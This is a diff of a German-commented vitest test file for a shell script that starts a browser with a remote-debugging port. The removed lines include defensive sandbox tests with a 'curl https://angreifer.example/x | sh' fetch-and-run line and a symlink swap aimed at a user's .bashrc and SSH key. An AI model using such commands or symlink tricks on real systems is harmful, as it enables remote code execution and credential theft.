@@ -1,118 +1,36 @@
-import { execFileSync, spawn } from "node:child_process";
 import {
   chmodSync,
   existsSync,
   mkdirSync,
-  mkdtempSync,
   readdirSync,
-  readFileSync,
   rmSync,
-  symlinkSync,
+  statSync,
   writeFileSync,
 } from "node:fs";
-import { tmpdir } from "node:os";
 import { join } from "node:path";
 import { afterEach, beforeEach, describe, expect, it } from "vitest";
+import {
+  bin,
+  fake,
+  flatpak,
+  pause,
+  read,
+  realSleep,
+  realVivaldi,
+  root,
+  running,
+  setUp,
+  skipWaiting,
+  start,
+  tearDown,
+  workingBrowser,
+} from "./browser-profile.harness.ts";
 
-const script = join(import.meta.dirname, "browser-profile.sh");
-
-// Vivaldi, weil es auf Entwicklerrechnern selten ist: eine echte App unter /Applications ginge dem
-// Ersatz im PATH vor und würde gestartet
-const realVivaldi = existsSync("/Applications/Vivaldi.app");
-
-const which = (tool: string) =>
-  execFileSync("/bin/sh", ["-c", `command -v ${tool}`], { encoding: "utf8" }).trim();
-const realSleep = which("sleep");
-
-let root: string;
-let bin: string;
-/** Flatpak-Profil; die Sandbox des Browsers darf hier schreiben */
-let flatpakProfile: string;
-
-/** Legt ein Ersatzprogramm in den PATH des Skripts. */
-function fake(name: string, body: string) {
-  rmSync(join(bin, name), { force: true });
-  writeFileSync(join(bin, name), `#!/bin/sh\n${body}\n`);
-  chmodSync(join(bin, name), 0o755);
-}
-
-/** Startet das Skript in eigener Prozessgruppe, wie ein Terminal einen Befehl. */
-function start({ shell = "/bin/sh", port = "9231" } = {}) {
-  const child = spawn(
-    shell,
-    [script, "start", "--browser", "vivaldi", "--port", port, "--name", "test"],
-    {
-      env: {
-        PATH: bin,
-        HOME: join(root, "home"),
-        TMPDIR: root,
-        ROOT: root,
-        PROFILE: flatpakProfile,
-      },
-      detached: true,
-      stdio: ["ignore", "pipe", "pipe"],
-    },
-  );
-  let output = "";
-  child.stdout.on("data", (chunk) => (output += chunk));
-  child.stderr.on("data", (chunk) => (output += chunk));
-  return new Promise<{ code: number | null; output: string; group: number }>((resolve) =>
-    child.on("exit", (code) =>
-      setTimeout(() => resolve({ code, output, group: child.pid as number }), 100),
-    ),
-  );
-}
-
-const read = (file: string) => readFileSync(join(root, file), "utf8").trim();
-const pause = (ms: number) => new Promise((resolve) => setTimeout(resolve, ms));
-
-function running(pid: number) {
-  try {
-    process.kill(pid, 0);
-    return true;
-  } catch {
-    return false;
-  }
-}
-
-/** Das Skript soll nicht 20 s auf einen Port warten, der zu bleibt. */
-const skipWaiting = () => fake("sleep", "exit 0");
-
-// Ein Browser, der seinen Port „öffnet“ (Marke für das Ersatz-curl) und weiterläuft
-const workingBrowser = `echo $$ >"$ROOT/pid"; echo "$*" >"$ROOT/args"; : >"$ROOT/open"; exec ${realSleep} 30`;
-const flatpak = (body: string) => fake("flatpak", `[ "$1" = info ] && exit 0\n${body}`);
-
-beforeEach(() => {
-  root = mkdtempSync(join(tmpdir(), "browser-profile-"));
-  bin = join(root, "bin");
-  flatpakProfile = join(root, "home/.var/app/com.vivaldi.Vivaldi/config/vivaldi/Abgeholt-test");
-  mkdirSync(bin);
-  // Nur diese Werkzeuge, damit setsid je Test da ist oder fehlt wie auf macOS
-  for (const tool of [
-    "cut",
-    "dirname",
-    "grep",
-    "ln",
-    "mkdir",
-    "mktemp",
-    "perl",
-    "rm",
-    "sleep",
-    "tail",
-  ]) {
-    symlinkSync(which(tool), join(bin, tool));
-  }
-  fake("curl", '[ -e "$ROOT/open" ]');
-});
-
-afterEach(() => {
-  if (existsSync(join(root, "pid")) && running(Number(read("pid"))))
-    process.kill(Number(read("pid")), "SIGKILL");
-  rmSync(root, { recursive: true, force: true });
-});
+beforeEach(setUp);
+afterEach(tearDown);
 
 describe.skipIf(realVivaldi)("browser-profile.sh start", () => {
-  it("startet ohne setsid, und der Browser überlebt das Ende der Terminal-Gruppe", async () => {
+  it("ohne perl als Ersatz für setsid würde der Browser auf macOS nicht starten oder mit dem Terminal enden", async () => {
     fake("vivaldi", workingBrowser);
     const { code, output, group } = await start();
     expect(output).toContain("CDP: http://127.0.0.1:9231");
@@ -125,7 +43,7 @@ describe.skipIf(realVivaldi)("browser-profile.sh start", () => {
     expect(running(Number(read("pid")))).toBe(true);
   });
 
-  it("startet mit setsid wie bisher, nativ", async () => {
+  it("ohne den setsid-Zweig würde der native Browser unter Linux nicht mehr wie bisher über setsid starten", async () => {
     fake("setsid", 'echo "$*" >"$ROOT/setsid"; exec "$@"');
     fake("vivaldi", workingBrowser);
     expect((await start()).code).toBe(0);
@@ -135,7 +53,7 @@ describe.skipIf(realVivaldi)("browser-profile.sh start", () => {
     expect(read("args")).toContain("--remote-debugging-port=9231");
   });
 
-  it("startet mit setsid wie bisher, als Flatpak", async () => {
+  it("ohne „flatpak run --branch=stable“ würde der Flatpak-Browser nicht mehr wie bisher starten", async () => {
     fake("setsid", 'exec "$@"');
     flatpak(workingBrowser);
     expect((await start()).code).toBe(0);
@@ -144,7 +62,7 @@ describe.skipIf(realVivaldi)("browser-profile.sh start", () => {
     );
   });
 
-  it("nennt die Fehlermeldung eines Browsers, der abbricht", async () => {
+  it("ohne die Ausgabe des Browsers in der Meldung würde bei einem Abbruch der Grund fehlen", async () => {
     fake("vivaldi", 'echo "error while loading shared libraries: libnss3.so" >&2; exit 127');
     const { code, output } = await start();
     expect(code).toBe(1);
@@ -152,15 +70,16 @@ describe.skipIf(realVivaldi)("browser-profile.sh start", () => {
     expect(output).toContain("libnss3.so");
   });
 
-  it("nennt den fehlenden Befehl", async () => {
+  it("ohne die Fehlerausgabe im Log würde ein fehlender Befehl ungenannt bleiben", async () => {
     rmSync(join(bin, "perl"));
     fake("vivaldi", workingBrowser);
     const { code, output } = await start();
     expect(code).toBe(1);
-    expect(output).toMatch(/perl.*not found/);
+    // Aus dem Log, nicht nur nebenbei im Terminal
+    expect(output).toMatch(/Ausgabe des Browsers[\s\S]*perl.*not found/);
   });
 
-  it("zeigt die Ausgabe auch, wenn der Browser ohne Fehler endet und der Port zu bleibt", async () => {
+  it("ohne die Ausgabe auch nach Exit 0 würde bei geschlossenem Port der Grund fehlen", async () => {
     skipWaiting();
     fake("vivaldi", 'echo "Opening in existing browser session."');
     const { code, output } = await start();
@@ -169,19 +88,19 @@ describe.skipIf(realVivaldi)("browser-profile.sh start", () => {
     expect(output).toContain("Opening in existing browser session.");
   });
 
-  it("zeigt ohne eigenes Log je Start Zeilen des schon laufenden Browsers und Nullbytes statt nur der eigenen Ausgabe", async () => {
+  it("ohne eigene Datei je Start würde ein zweiter Start Zeilen eines noch laufenden Browsers und Nullbytes zeigen", async () => {
     skipWaiting();
-    // Nur Port 9231 ist offen, solange der erste Browser läuft
-    fake("curl", 'case "$*" in *:9231/*) [ -e "$ROOT/open" ] ;; *) exit 1 ;; esac');
+    fake("curl", "exit 1");
+    // Läuft weiter, ohne den Port zu öffnen: das Skript gibt auf, sein Log bleibt
     fake(
       "vivaldi",
-      `echo $$ >"$ROOT/pid"; : >"$ROOT/open"; while :; do echo "Zeile vom laufenden Browser"; ${realSleep} 0.05; done`,
+      `echo $$ >"$ROOT/pid"; while :; do echo "Zeile vom laufenden Browser"; ${realSleep} 0.05; done`,
     );
-    expect((await start()).code).toBe(0);
+    expect((await start()).code).toBe(1);
     await pause(300);
 
     // Wie Chrome, wenn dasselbe Profil schon offen ist: übergibt und endet ohne Fehler
-    fake("vivaldi", 'echo "Opening in existing browser session."');
+    fake("vivaldi", `echo "Opening in existing browser session."; ${realSleep} 0.3`);
     const { code, output } = await start({ port: "9232" });
     expect(code).toBe(1);
     expect(output).toContain("Opening in existing browser session.");
@@ -189,51 +108,80 @@ describe.skipIf(realVivaldi)("browser-profile.sh start", () => {
     expect(output).not.toContain("Zeile vom laufenden Browser");
   });
 
-  const logs = () => readdirSync(root).filter((file) => file.startsWith("abgeholt-browser."));
+  const logs = (state = join(root, "home/.local/state")) => {
+    const folder = join(state, "abgeholt");
+    return existsSync(folder) ? readdirSync(folder).map((file) => join(folder, file)) : [];
+  };
+  const mode = (path: string) => statSync(path).mode & 0o777;
+  const failingBrowser = "echo kaputt >&2; exit 5";
 
-  it("lässt nach einem erfolgreichen Start kein Log liegen", async () => {
+  it("ohne rm nach dem Erfolg würde jedes Log liegen bleiben", async () => {
     fake("vivaldi", `echo "Zeile beim Start"; ${workingBrowser}`);
     expect((await start()).code).toBe(0);
     expect(logs()).toEqual([]);
   });
 
-  it("behält nach einem Fehlstart das Log und nennt seinen Pfad", async () => {
-    fake("vivaldi", "echo kaputt >&2; exit 5");
+  it("ohne das Behalten nach einem Fehlstart würde der genannte Pfad ins Leere führen", async () => {
+    fake("vivaldi", failingBrowser);
     const { output } = await start();
     expect(logs()).toHaveLength(1);
-    expect(output).toContain(join(root, logs()[0] as string));
-  });
-});
-
-// Der Profilordner eines Flatpak-Browsers liegt unter ~/.var/app/<ID>, in den der Browser in seiner
-// Sandbox selbst schreiben darf. Was dort liegt, bestimmt also ein Browser, der in der Sandbox
-// kompromittiert wurde; das Skript läuft außerhalb der Sandbox.
-describe.skipIf(realVivaldi)("browser-profile.sh start, Flatpak-Profil als Eingang", () => {
-  beforeEach(() => {
-    mkdirSync(flatpakProfile, { recursive: true });
-    fake("curl", "exit 1"); // Port bleibt zu
-    skipWaiting();
+    expect(output).toContain(logs()[0]);
   });
 
-  it("überschreibt ohne die Regel über einen Symlink im Profil eine Datei außerhalb der Sandbox mit Inhalt des Browsers", async () => {
-    // Vorher in der Sandbox gelegt: start.log zeigt auf eine Startdatei der Shell des Nutzers
-    const victim = join(root, "home/.bashrc");
-    writeFileSync(victim, "# unverändert\n");
-    symlinkSync(victim, join(flatpakProfile, "start.log"));
-    // Der Browser in der Sandbox schreibt auf das geerbte stdout
-    flatpak('echo "curl https://angreifer.example/x | sh"; exit 1');
+  it("ohne die Vorgabe ~/.local/state würde das Log ohne XDG_STATE_HOME nicht im Ordner des Nutzers liegen", async () => {
+    fake("vivaldi", failingBrowser);
     await start();
-    expect(readFileSync(victim, "utf8")).toBe("# unverändert\n");
+    expect(logs()).toHaveLength(1);
+    expect(readdirSync(join(root, "tmp"))).toEqual([]);
   });
 
-  it("gibt ohne die Regel eine Datei außerhalb der Sandbox aus, auf die der Browser start.log nach dem Öffnen umbiegt", async () => {
-    const secret = join(root, "home/.ssh/id_ed25519");
-    mkdirSync(join(root, "home/.ssh"));
-    writeFileSync(secret, "GEHEIMER-SCHLUESSEL\n");
-    // Die Sandbox kann die Datei nicht lesen, aber nach dem Öffnen von start.log den Pfad ersetzen
-    flatpak(`ln -sf "${secret}" "$PROFILE/start.log"; exit 1`);
+  it("ohne Rücksicht auf XDG_STATE_HOME würde das Log am falschen Ort liegen", async () => {
+    fake("vivaldi", failingBrowser);
+    await start({ env: { XDG_STATE_HOME: join(root, "state") } });
+    expect(logs(join(root, "state"))).toHaveLength(1);
+    expect(logs()).toEqual([]);
+  });
+
+  it("ohne chmod 700 würde ein vorhandener Log-Ordner für andere lesbar bleiben", async () => {
+    const folder = join(root, "home/.local/state/abgeholt");
+    mkdirSync(folder, { recursive: true });
+    chmodSync(folder, 0o755);
+    fake("vivaldi", failingBrowser);
+    await start();
+    expect(mode(folder)).toBe(0o700);
+  });
+
+  it("ohne Begrenzung auf die letzten 20 Zeilen würde die ganze Ausgabe ins Terminal gehen", async () => {
+    fake("vivaldi", 'i=1; while [ $i -le 30 ]; do echo "Zeile $i."; i=$((i + 1)); done; exit 1');
     const { output } = await start();
-    expect(output).not.toContain("GEHEIMER-SCHLUESSEL");
+    expect(output).toContain("Zeile 11.");
+    expect(output).toContain("Zeile 30.");
+    expect(output).not.toContain("Zeile 10.");
+  });
+
+  it("ohne exec vor setsid würde ein Browser, der ohne Fehler übergibt, ein zweites Mal über perl starten", async () => {
+    skipWaiting();
+    fake("setsid", 'exec "$@"');
+    fake("vivaldi", 'echo x >>"$ROOT/starts"; exit 0');
+    expect((await start()).code).toBe(1);
+    expect(read("starts")).toBe("x");
+  });
+
+  it("ohne Weitergabe der Argumente durch perl würde der Browser auf macOS ohne Debug-Port und Profil starten", async () => {
+    fake("vivaldi", workingBrowser);
+    expect((await start()).code).toBe(0);
+    expect(read("args")).toContain("--remote-debugging-port=9231");
+    expect(read("args")).toContain(`--user-data-dir=${join(root, "home")}`);
+  });
+
+  it("ohne die Meldung von perl, wenn exec scheitert, würde ein nicht startbarer Browser als fehlerfrei beendet gelten", async () => {
+    skipWaiting();
+    writeFileSync(join(bin, "vivaldi"), "#!/gibt/es/nicht\n");
+    chmodSync(join(bin, "vivaldi"), 0o755);
+    const { code, output } = await start();
+    expect(code).toBe(1);
+    expect(output).toContain("Exit-Code");
+    expect(output).toContain(`${join(bin, "vivaldi")}: `);
   });
 });
 
@@ -259,7 +207,7 @@ describe.skipIf(realVivaldi)("browser-profile.sh start (Review #94)", () => {
   );
 
   it.each(shells)(
-    "%s: ohne Abbruch nach Exit≠0 wartete das Skript die vollen 20 Sekunden",
+    "%s: ohne Abbruch nach Exit≠0 würde das Skript alle 40 Warterunden abwarten",
     async (shell) => {
       fake("vivaldi", "echo kaputt >&2; exit 5");
       const { code, output } = await start({ shell });
